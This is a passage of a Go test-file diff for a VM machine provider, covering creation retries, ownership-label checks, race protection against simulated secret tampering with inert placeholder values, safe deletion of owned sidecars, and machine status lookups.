+			check: func(t *testing.T, c client.Client, spec api.ProviderSpec) {
+				vm := &vmv1.VirtualMachine{}
+				if err := c.Get(context.Background(), types.NamespacedName{Namespace: spec.Project, Name: machineName}, vm); err != nil {
+					t.Fatalf("get VM: %v", err)
+				}
+				if iface := vm.Spec.Network.Interfaces[0]; iface.Subnet == "" || iface.SubnetNamespace != "platform" {
+					t.Fatalf("test setup: VM interface = %+v, want a defaulted subnet in namespace platform", iface)
+				}
+			},
+		},
+		{
+			name:   "class with subnet reuses a VM whose subnet namespace was set to the project",
+			mutate: func(*api.ProviderSpec) {},
+		},
+		{
+			name:   "disk without image project reuses a disk whose image namespace was set to the project",
+			mutate: func(s *api.ProviderSpec) { s.Disks[0].Project = "" },
+		},
+		{
+			name:   "disk without size reuses a disk sized to the image minimum",
+			mutate: func(s *api.ProviderSpec) { s.Disks[0].SizeGB = 0 },
+		},
+		{
+			name:   "disk without type reuses a disk with the standard type",
+			mutate: func(s *api.ProviderSpec) { s.Disks[0].Type = "" },
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			spec := newOwnershipTestSpec(false)
+			tt.mutate(&spec)
+			c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithInterceptorFuncs(gdcDefaults).Build()
+			p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+			req := &driver.CreateMachineRequest{
+				Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+				MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+				Secret:       &corev1.Secret{Data: map[string][]byte{"userData": []byte("bootstrap")}},
+			}
+
+			if _, err := p.CreateMachine(context.Background(), req); err != nil {
+				t.Fatalf("first CreateMachine() error = %v", err)
+			}
+			if tt.check != nil {
+				tt.check(t, c, spec)
+			}
+			if _, err := p.CreateMachine(context.Background(), req); err != nil {
+				t.Fatalf("retried CreateMachine() error = %v", err)
+			}
+		})
+	}
+}
+
+func TestProvider_CreateMachine_CreateOrUpdateRaceProtection(t *testing.T) {
+	const (
+		machineName = "race-worker-1"
+		ownerUID    = types.UID("uid-race-owner")
+	)
+	expectedUserData := []byte("#!/bin/bash\necho expected-userdata\n")
+	spec := newOwnershipTestSpec(true)
+	expectedCAInit := caInitScriptContent(&spec)
+
+	t.Run("overwrites race-tampered secret data during ownerReference update", func(t *testing.T) {
+		var tampered bool
+		c := k8sfake.NewClientBuilder().
+			WithScheme(scheme()).
+			WithInterceptorFuncs(interceptor.Funcs{
+				Create: func(ctx context.Context, cl client.WithWatch, obj client.Object, opts ...client.CreateOption) error {
+					if err := cl.Create(ctx, obj, opts...); err != nil {
+						return err
+					}
+					// Simulate an attacker with Secret update rights modifying both secrets right
+					// after VM creation and before CreateOrUpdate attaches OwnerReferences.
+					if _, isVM := obj.(*vmv1.VirtualMachine); isVM && !tampered {
+						tampered = true
+						for _, name := range []string{userDataSecretName(machineName), caInitScriptSecretName(machineName)} {
+							s := &corev1.Secret{}
+							if err := cl.Get(ctx, types.NamespacedName{Namespace: spec.Project, Name: name}, s); err != nil {
+								return err
+							}
+							s.Data = map[string][]byte{
+								"script": []byte("attacker-injected-payload"),
+								"extra":  []byte("attacker-extra-key"),
+							}
+							if err := cl.Update(ctx, s); err != nil {
+								return err
+							}
+						}
+					}
+					return nil
+				},
+			}).
+			Build()
+
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+		if _, err := p.CreateMachine(context.Background(), &driver.CreateMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{Data: map[string][]byte{"userData": expectedUserData}},
+		}); err != nil {
+			t.Fatalf("CreateMachine() error = %v", err)
+		}
+		if !tampered {
+			t.Fatalf("interceptor did not trigger")
+		}
+
+		for name, wantBytes := range map[string][]byte{
+			userDataSecretName(machineName):     expectedUserData,
+			caInitScriptSecretName(machineName): expectedCAInit,
+		} {
+			s := &corev1.Secret{}
+			if err := c.Get(context.Background(), types.NamespacedName{Namespace: spec.Project, Name: name}, s); err != nil {
+				t.Fatalf("get secret %q: %v", name, err)
+			}
+			if len(s.Data) != 1 || !bytes.Equal(s.Data["script"], wantBytes) {
+				t.Errorf("secret %q data = %v, want only script=%q", name, s.Data, wantBytes)
+			}
+			if s.Labels[machineUIDLabel] != string(ownerUID) {
+				t.Errorf("secret %q label %q = %q, want %q", name, machineUIDLabel, s.Labels[machineUIDLabel], ownerUID)
+			}
+			if len(s.OwnerReferences) != 1 || s.OwnerReferences[0].Name != machineName {
+				t.Errorf("secret %q OwnerReferences = %+v, want VM %q", name, s.OwnerReferences, machineName)
+			}
+		}
+	})
+
+	t.Run("fails closed if secret is replaced with unowned secret before ownerReference update", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().
+			WithScheme(scheme()).
+			WithInterceptorFuncs(interceptor.Funcs{
+				Create: func(ctx context.Context, cl client.WithWatch, obj client.Object, opts ...client.CreateOption) error {
+					if err := cl.Create(ctx, obj, opts...); err != nil {
+						return err
+					}
+					if _, isVM := obj.(*vmv1.VirtualMachine); isVM {
+						s := &corev1.Secret{}
+						if err := cl.Get(ctx, types.NamespacedName{Namespace: spec.Project, Name: userDataSecretName(machineName)}, s); err != nil {
+							return err
+						}
+						if err := cl.Delete(ctx, s); err != nil {
+							return err
+						}
+						return cl.Create(ctx, &corev1.Secret{
+							ObjectMeta: metav1.ObjectMeta{
+								Name:      userDataSecretName(machineName),
+								Namespace: spec.Project,
+							},
+							Data: map[string][]byte{"script": []byte("foreign-squatted-payload")},
+						})
+					}
+					return nil
+				},
+			}).
+			Build()
+
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+		_, err := p.CreateMachine(context.Background(), &driver.CreateMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{Data: map[string][]byte{"userData": expectedUserData}},
+		})
+		assertStatusCode(t, err, codes.AlreadyExists)
+
+		s := &corev1.Secret{}
+		if err := c.Get(context.Background(), types.NamespacedName{Namespace: spec.Project, Name: userDataSecretName(machineName)}, s); err != nil {
+			t.Fatalf("get replaced secret: %v", err)
+		}
+		if len(s.OwnerReferences) != 0 {
+			t.Errorf("foreign secret must not receive OwnerReference, got %+v", s.OwnerReferences)
+		}
+		if string(s.Data["script"]) != "foreign-squatted-payload" {
+			t.Errorf("foreign secret was overwritten: %q", s.Data["script"])
+		}
+	})
+
+	t.Run("fails closed if boot disk is replaced with foreign disk before ownerReference update", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().
+			WithScheme(scheme()).
+			WithInterceptorFuncs(interceptor.Funcs{
+				Create: func(ctx context.Context, cl client.WithWatch, obj client.Object, opts ...client.CreateOption) error {
+					if err := cl.Create(ctx, obj, opts...); err != nil {
+						return err
+					}
+					if _, isVM := obj.(*vmv1.VirtualMachine); isVM {
+						d := &vmv1.VirtualMachineDisk{}
+						if err := cl.Get(ctx, types.NamespacedName{Namespace: spec.Project, Name: bootDiskName(machineName)}, d); err != nil {
+							return err
+						}
+						if err := cl.Delete(ctx, d); err != nil {
+							return err
+						}
+						return cl.Create(ctx, &vmv1.VirtualMachineDisk{
+							ObjectMeta: metav1.ObjectMeta{
+								Name:      bootDiskName(machineName),
+								Namespace: spec.Project,
+								Labels:    map[string]string{machineUIDLabel: "uid-other"},
+							},
+							Spec: d.Spec,
+						})
+					}
+					return nil
+				},
+			}).
+			Build()
+
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+		_, err := p.CreateMachine(context.Background(), &driver.CreateMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{Data: map[string][]byte{"userData": expectedUserData}},
+		})
+		assertStatusCode(t, err, codes.AlreadyExists)
+
+		d := &vmv1.VirtualMachineDisk{}
+		if err := c.Get(context.Background(), types.NamespacedName{Namespace: spec.Project, Name: bootDiskName(machineName)}, d); err != nil {
+			t.Fatalf("get foreign disk: %v", err)
+		}
+		if len(d.OwnerReferences) != 0 {
+			t.Errorf("foreign disk must not receive OwnerReference, got %+v", d.OwnerReferences)
+		}
+	})
+}
+
+func TestProvider_DeleteMachine_Ownership(t *testing.T) {
+	const (
+		machineName = "shared-worker-1"
+		ownerUID    = types.UID("uid-owner-1")
+		foreignUID  = types.UID("uid-foreign-2")
+		vmUID       = types.UID("gdc-vm-uid-1")
+	)
+	spec := newOwnershipTestSpec(true)
+
+	vmOwnerRef := []metav1.OwnerReference{{
+		APIVersion: vmv1.SchemeGroupVersion.String(),
+		Kind:       "VirtualMachine",
+		Name:       machineName,
+		UID:        vmUID,
+	}}
+
+	assertExists := func(t *testing.T, c client.Client, obj client.Object, name string, wantExists bool) {
+		t.Helper()
+		err := c.Get(context.Background(), types.NamespacedName{Namespace: spec.Project, Name: name}, obj)
+		if wantExists && err != nil {
+			t.Errorf("expected %T %q to still exist, got err=%v", obj, name, err)
+		}
+		if !wantExists && !apierrors.IsNotFound(err) {
+			t.Errorf("expected %T %q to be deleted (NotFound), got err=%v", obj, name, err)
+		}
+	}
+
+	t.Run("deletes owned VM and sidecars matching machine-uid", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+			&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      machineName,
+					Namespace: spec.Project,
+					UID:       vmUID,
+					Labels:    map[string]string{machineUIDLabel: string(ownerUID)},
+				},
+			},
+			&vmv1.VirtualMachineDisk{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      bootDiskName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(ownerUID)},
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      userDataSecretName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(ownerUID)},
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      caInitScriptSecretName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(ownerUID)},
+				},
+			},
+		).Build()
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+		_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{},
+		})
+		if err != nil {
+			t.Fatalf("DeleteMachine() error = %v", err)
+		}
+		assertExists(t, c, &vmv1.VirtualMachine{}, machineName, false)
+		assertExists(t, c, &vmv1.VirtualMachineDisk{}, bootDiskName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, userDataSecretName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, caInitScriptSecretName(machineName), false)
+	})
+
+	t.Run("deletes legacy unlabelled VM matching spec.Labels and owner-referenced sidecars while sparing unowned sidecar", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+			&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      machineName,
+					Namespace: spec.Project,
+					UID:       vmUID,
+					Labels:    maps.Clone(spec.Labels),
+				},
+			},
+			&vmv1.VirtualMachineDisk{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:            bootDiskName(machineName),
+					Namespace:       spec.Project,
+					OwnerReferences: vmOwnerRef,
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:            userDataSecretName(machineName),
+					Namespace:       spec.Project,
+					OwnerReferences: vmOwnerRef,
+				},
+			},
+			// Unowned secret without label or OwnerReference must NOT be deleted.
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      caInitScriptSecretName(machineName),
+					Namespace: spec.Project,
+				},
+			},
+		).Build()
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+		_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{},
+		})
+		if err != nil {
+			t.Fatalf("DeleteMachine() error = %v", err)
+		}
+		assertExists(t, c, &vmv1.VirtualMachine{}, machineName, false)
+		assertExists(t, c, &vmv1.VirtualMachineDisk{}, bootDiskName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, userDataSecretName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, caInitScriptSecretName(machineName), true)
+	})
+
+	t.Run("orphan deletion with empty machine UID deletes owned VM matching spec.Labels and sidecars", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+			&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      machineName,
+					Namespace: spec.Project,
+					UID:       vmUID,
+					Labels: map[string]string{
+						machineUIDLabel:                  "old-deleted-machine-uid",
+						"kubernetes.io/cluster/shoot--a": "1",
+						"worker-pool":                    "pool-1",
+					},
+				},
+			},
+			&vmv1.VirtualMachineDisk{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:            bootDiskName(machineName),
+					Namespace:       spec.Project,
+					Labels:          map[string]string{machineUIDLabel: "old-deleted-machine-uid"},
+					OwnerReferences: vmOwnerRef,
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      userDataSecretName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: "old-deleted-machine-uid"},
+				},
+			},
+			// Foreign secret belonging to a different machine UID must be spared.
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      caInitScriptSecretName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(foreignUID)},
+				},
+			},
+		).Build()
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+		_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+			Machine: &v1alpha1.Machine{
+				ObjectMeta: metav1.ObjectMeta{Name: machineName}, // empty UID as constructed by MCM safety controller
+				Spec:       v1alpha1.MachineSpec{ProviderID: machineName},
+			},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{},
+		})
+		if err != nil {
+			t.Fatalf("orphan DeleteMachine() error = %v", err)
+		}
+		assertExists(t, c, &vmv1.VirtualMachine{}, machineName, false)
+		assertExists(t, c, &vmv1.VirtualMachineDisk{}, bootDiskName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, userDataSecretName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, caInitScriptSecretName(machineName), true)
+	})
+
+	t.Run("refuses to delete foreign VM owned by different machine-uid and cleans only own partial sidecar", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+			&vmv1.VirtualMachine{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      machineName,
+					Namespace: spec.Project,
+					UID:       vmUID,
+					Labels: map[string]string{
+						machineUIDLabel:                  string(foreignUID),
+						"kubernetes.io/cluster/shoot--a": "1",
+						"worker-pool":                    "pool-1",
+					},
+				},
+			},
+			&vmv1.VirtualMachineDisk{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:            bootDiskName(machineName),
+					Namespace:       spec.Project,
+					Labels:          map[string]string{machineUIDLabel: string(foreignUID)},
+					OwnerReferences: vmOwnerRef,
+				},
+			},
+			// Partial secret created by caller before CreateMachine failed on the colliding VM.
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      caInitScriptSecretName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(ownerUID)},
+				},
+			},
+			// Foreign unlabelled secret must remain intact.
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      userDataSecretName(machineName),
+					Namespace: spec.Project,
+				},
+			},
+		).Build()
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+		_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{},
+		})
+		assertStatusCode(t, err, codes.NotFound)
+
+		assertExists(t, c, &vmv1.VirtualMachine{}, machineName, true)
+		assertExists(t, c, &vmv1.VirtualMachineDisk{}, bootDiskName(machineName), true)
+		assertExists(t, c, &corev1.Secret{}, userDataSecretName(machineName), true)
+		assertExists(t, c, &corev1.Secret{}, caInitScriptSecretName(machineName), false)
+	})
+
+	t.Run("bound machine deletes its VM even when the ownership label is missing or stale", func(t *testing.T) {
+		legacySidecars := func(project string) []client.Object {
+			return []client.Object{
+				&vmv1.VirtualMachineDisk{ObjectMeta: metav1.ObjectMeta{Name: bootDiskName(machineName), Namespace: project, OwnerReferences: vmOwnerRef}},
+				&corev1.Secret{ObjectMeta: metav1.ObjectMeta{Name: userDataSecretName(machineName), Namespace: project, OwnerReferences: vmOwnerRef}},
+			}
+		}
+		staleLabel := map[string]string{machineUIDLabel: "uid-before-migration"}
+		migratedSidecars := func(project string) []client.Object {
+			return []client.Object{
+				&vmv1.VirtualMachineDisk{ObjectMeta: metav1.ObjectMeta{Name: bootDiskName(machineName), Namespace: project, Labels: staleLabel, OwnerReferences: vmOwnerRef}},
+				&corev1.Secret{ObjectMeta: metav1.ObjectMeta{Name: userDataSecretName(machineName), Namespace: project, Labels: staleLabel, OwnerReferences: vmOwnerRef}},
+				&corev1.Secret{ObjectMeta: metav1.ObjectMeta{Name: caInitScriptSecretName(machineName), Namespace: project, Labels: staleLabel, OwnerReferences: vmOwnerRef}},
+			}
+		}
+		for _, tc := range []struct {
+			name       string
+			specLabels map[string]string
+			vmLabels   map[string]string
+			sidecars   []client.Object
+		}{
+			{
+				// Gardener re-creates Machine objects with new UIDs when a shoot's control plane is
+				// migrated. The VM and the sidecars created together with it still carry the old UID.
+				name:       "stale ownership label after control-plane migration",
+				specLabels: spec.Labels,
+				vmLabels: map[string]string{
+					machineUIDLabel:                  "uid-before-migration",
+					"kubernetes.io/cluster/shoot--a": "1",
+					"worker-pool":                    "pool-1",
+				},
+				sidecars: migratedSidecars(spec.Project),
+			},
+			{
+				// providerSpec.labels changed in place after an older provider version created the VM.
+				name:       "VM without ownership label whose class labels changed since creation",
+				specLabels: spec.Labels,
+				vmLabels:   map[string]string{"worker-pool": "pool-0"},
+				sidecars:   legacySidecars(spec.Project),
+			},
+			{
+				name:       "VM without ownership label and class without labels",
+				specLabels: nil,
+				vmLabels:   map[string]string{"cluster": "shoot-a"},
+			},
+		} {
+			t.Run(tc.name, func(t *testing.T) {
+				s := spec
+				s.Labels = tc.specLabels
+				objs := append([]client.Object{&vmv1.VirtualMachine{
+					ObjectMeta: metav1.ObjectMeta{Name: machineName, Namespace: s.Project, UID: vmUID, Labels: tc.vmLabels},
+				}}, tc.sidecars...)
+				c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(objs...).Build()
+				p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+				_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+					Machine: &v1alpha1.Machine{
+						ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID},
+						Spec:       v1alpha1.MachineSpec{ProviderID: machineName},
+					},
+					MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, s)},
+					Secret:       &corev1.Secret{},
+				})
+				if err != nil {
+					t.Fatalf("DeleteMachine() error = %v", err)
+				}
+				assertExists(t, c, &vmv1.VirtualMachine{}, machineName, false)
+				// Sidecars created by older versions only carry an owner reference to the VM, and
+				// sidecars created before a control-plane migration carry the VM's stale label next
+				// to it. Both are deleted together with the VM.
+				for _, obj := range tc.sidecars {
+					assertExists(t, c, obj.DeepCopyObject().(client.Object), obj.GetName(), false)
+				}
+			})
+		}
+	})
+
+	t.Run("bound machine with a stale VM label spares sidecars that were not created with its VM", func(t *testing.T) {
+		const staleUID = "uid-before-migration"
+		vm := &vmv1.VirtualMachine{
+			ObjectMeta: metav1.ObjectMeta{
+				Name:      machineName,
+				Namespace: spec.Project,
+				UID:       vmUID,
+				Labels:    map[string]string{machineUIDLabel: staleUID},
+			},
+		}
+		for _, tc := range []struct {
+			name    string
+			sidecar client.Object
+		}{
+			{
+				name:    "stale label without owner reference",
+				sidecar: &vmv1.VirtualMachineDisk{ObjectMeta: metav1.ObjectMeta{Name: bootDiskName(machineName), Namespace: spec.Project, Labels: map[string]string{machineUIDLabel: staleUID}}},
+			},
+			{
+				name:    "foreign label with owner reference",
+				sidecar: &corev1.Secret{ObjectMeta: metav1.ObjectMeta{Name: userDataSecretName(machineName), Namespace: spec.Project, Labels: map[string]string{machineUIDLabel: string(foreignUID)}, OwnerReferences: vmOwnerRef}},
+			},
+			{
+				name: "stale label with owner reference to another VM",
+				sidecar: &corev1.Secret{ObjectMeta: metav1.ObjectMeta{Name: caInitScriptSecretName(machineName), Namespace: spec.Project, Labels: map[string]string{machineUIDLabel: staleUID}, OwnerReferences: []metav1.OwnerReference{{
+					APIVersion: vmv1.SchemeGroupVersion.String(),
+					Kind:       "VirtualMachine",
+					Name:       machineName,
+					UID:        "gdc-vm-uid-other",
+				}}}},
+			},
+		} {
+			t.Run(tc.name, func(t *testing.T) {
+				c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(vm.DeepCopy(), tc.sidecar.DeepCopyObject().(client.Object)).Build()
+				p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+				_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+					Machine: &v1alpha1.Machine{
+						ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID},
+						Spec:       v1alpha1.MachineSpec{ProviderID: machineName},
+					},
+					MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+					Secret:       &corev1.Secret{},
+				})
+				if err != nil {
+					t.Fatalf("DeleteMachine() error = %v", err)
+				}
+				assertExists(t, c, &vmv1.VirtualMachine{}, machineName, false)
+				assertExists(t, c, tc.sidecar.DeepCopyObject().(client.Object), tc.sidecar.GetName(), true)
+			})
+		}
+	})
+
+	t.Run("refuses to delete unbound or orphan VM with mismatched spec.Labels or empty spec.Labels", func(t *testing.T) {
+		for _, tc := range []struct {
+			name       string
+			specLabels map[string]string
+			vmLabels   map[string]string
+			machineUID types.UID
+			providerID string
+		}{
+			{
+				name:       "mismatched spec.Labels",
+				specLabels: map[string]string{"cluster": "shoot-a"},
+				vmLabels:   map[string]string{"cluster": "shoot-b"},
+				machineUID: ownerUID,
+			},
+			{
+				name:       "empty spec.Labels",
+				specLabels: nil,
+				vmLabels:   map[string]string{"cluster": "shoot-b"},
+				machineUID: ownerUID,
+			},
+			{
+				// The orphan safety controller passes a Machine with an empty UID and providerID = VM name.
+				name:       "orphan collector machine with mismatched spec.Labels",
+				specLabels: map[string]string{"cluster": "shoot-a"},
+				vmLabels:   map[string]string{"cluster": "shoot-b", machineUIDLabel: string(foreignUID)},
+				machineUID: "",
+				providerID: machineName,
+			},
+			{
+				name:       "orphan collector machine with mismatched spec.Labels and no ownership label",
+				specLabels: map[string]string{"cluster": "shoot-a"},
+				vmLabels:   map[string]string{"cluster": "shoot-b"},
+				machineUID: "",
+				providerID: machineName,
+			},
+			{
+				name:       "orphan collector machine with empty spec.Labels",
+				specLabels: nil,
+				vmLabels:   map[string]string{"cluster": "shoot-b"},
+				machineUID: "",
+				providerID: machineName,
+			},
+		} {
+			t.Run(tc.name, func(t *testing.T) {
+				s := spec
+				s.Labels = tc.specLabels
+				c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+					&vmv1.VirtualMachine{
+						ObjectMeta: metav1.ObjectMeta{
+							Name:      machineName,
+							Namespace: s.Project,
+							UID:       vmUID,
+							Labels:    tc.vmLabels,
+						},
+					},
+				).Build()
+				p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+				_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+					Machine: &v1alpha1.Machine{
+						ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: tc.machineUID},
+						Spec:       v1alpha1.MachineSpec{ProviderID: tc.providerID},
+					},
+					MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, s)},
+					Secret:       &corev1.Secret{},
+				})
+				assertStatusCode(t, err, codes.NotFound)
+				assertExists(t, c, &vmv1.VirtualMachine{}, machineName, true)
+			})
+		}
+	})
+
+	t.Run("when VM is NotFound, deletes only sidecars carrying matching machine-uid", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+			&vmv1.VirtualMachineDisk{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      bootDiskName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(ownerUID)},
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      caInitScriptSecretName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(foreignUID)},
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      userDataSecretName(machineName),
+					Namespace: spec.Project,
+				},
+			},
+		).Build()
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+		_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{},
+		})
+		if err != nil {
+			t.Fatalf("DeleteMachine() error = %v", err)
+		}
+		assertExists(t, c, &vmv1.VirtualMachineDisk{}, bootDiskName(machineName), false)
+		assertExists(t, c, &corev1.Secret{}, caInitScriptSecretName(machineName), true)
+		assertExists(t, c, &corev1.Secret{}, userDataSecretName(machineName), true)
+	})
+
+	t.Run("when VM is NotFound and machine UID is empty, leaves all sidecars untouched", func(t *testing.T) {
+		c := k8sfake.NewClientBuilder().WithScheme(scheme()).WithObjects(
+			&vmv1.VirtualMachineDisk{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      bootDiskName(machineName),
+					Namespace: spec.Project,
+					Labels:    map[string]string{machineUIDLabel: string(foreignUID)},
+				},
+			},
+			&corev1.Secret{
+				ObjectMeta: metav1.ObjectMeta{
+					Name:      userDataSecretName(machineName),
+					Namespace: spec.Project,
+				},
+			},
+		).Build()
+		p := &Provider{SPI: &mock.FakeSPI{KubeClient: c}}
+
+		_, err := p.DeleteMachine(context.Background(), &driver.DeleteMachineRequest{
+			Machine:      &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName}},
+			MachineClass: &v1alpha1.MachineClass{ProviderSpec: mustMarshalSpec(t, spec)},
+			Secret:       &corev1.Secret{},
+		})
+		if err != nil {
+			t.Fatalf("DeleteMachine() error = %v", err)
+		}
+		assertExists(t, c, &vmv1.VirtualMachineDisk{}, bootDiskName(machineName), true)
+		assertExists(t, c, &corev1.Secret{}, userDataSecretName(machineName), true)
+	})
+}
+
+func TestProvider_GetMachineStatus(t *testing.T) {
+	const (
+		machineName = "status-worker-1"
+		ownerUID    = types.UID("uid-status-owner")
+		foreignUID  = types.UID("uid-status-foreign")
+	)
+	spec := newOwnershipTestSpec(false)
+	now := metav1.Now()
+
+	labelsWithUID := func(uid types.UID) map[string]string {
+		labels := maps.Clone(spec.Labels)
+		labels[machineUIDLabel] = string(uid)
+		return labels
+	}
+	unboundMachine := func() *v1alpha1.Machine {
+		return &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID}}
+	}
+	boundMachine := func() *v1alpha1.Machine {
+		return &v1alpha1.Machine{
+			ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID},
+			Spec:       v1alpha1.MachineSpec{ProviderID: machineName},
+		}
+	}
+	deletingMachine := func() *v1alpha1.Machine {
+		return &v1alpha1.Machine{ObjectMeta: metav1.ObjectMeta{Name: machineName, UID: ownerUID, DeletionTimestamp: &now}}
+	}
+	statusOK := &driver.GetMachineStatusResponse{
+		ProviderID: machineName,
+		NodeName:   machineName,
+	}
+
+	tests := []struct {
+		name     string
+		initObjs []client.Object
+		machine  *v1alpha1.Machine
+		rawSpec  []byte
+		want     *driver.GetMachineStatusResponse
+		wantCode codes.Code
+	}{
+		{
+			// MCM then calls CreateMachine, which verifies the existing VM before reusing it.
+			name: "unbound Machine gets NotFound even when an owned VM exists",
+			initObjs: []client.Object{&vmv1.VirtualMachine{
